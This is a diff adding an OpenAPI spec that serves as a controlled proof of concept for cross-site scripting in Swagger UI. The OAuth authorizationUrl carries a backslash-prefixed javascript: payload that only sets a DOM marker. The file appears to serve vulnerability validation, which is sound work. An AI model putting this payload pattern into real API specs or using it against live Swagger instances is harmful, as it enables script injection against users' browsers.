@@ -1,0 +1,44 @@
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "UFABC Next - OAuth URL local-origin validation",
+    "version": "1.0.0",
+    "description": "Controlled proof of concept. The OAuth URL only sets a DOM marker in the Swagger UI opener; it makes no network request."
+  },
+  "servers": [
+    {
+      "url": "https://example.invalid"
+    }
+  ],
+  "components": {
+    "securitySchemes": {
+      "localOriginProbe": {
+        "type": "oauth2",
+        "flows": {
+          "authorizationCode": {
+            "authorizationUrl": "\\javascript:window.opener.document.documentElement.dataset.swaggerXss='confirmed'//",
+            "tokenUrl": "https://example.invalid/token",
+            "scopes": {}
+          }
+        }
+      }
+    }
+  },
+  "security": [
+    {
+      "localOriginProbe": []
+    }
+  ],
+  "paths": {
+    "/validation-only": {
+      "get": {
+        "summary": "Display-only validation operation",
+        "responses": {
+          "200": {
+            "description": "No request should be sent."
+          }
+        }
+      }
+    }
+  }
+}
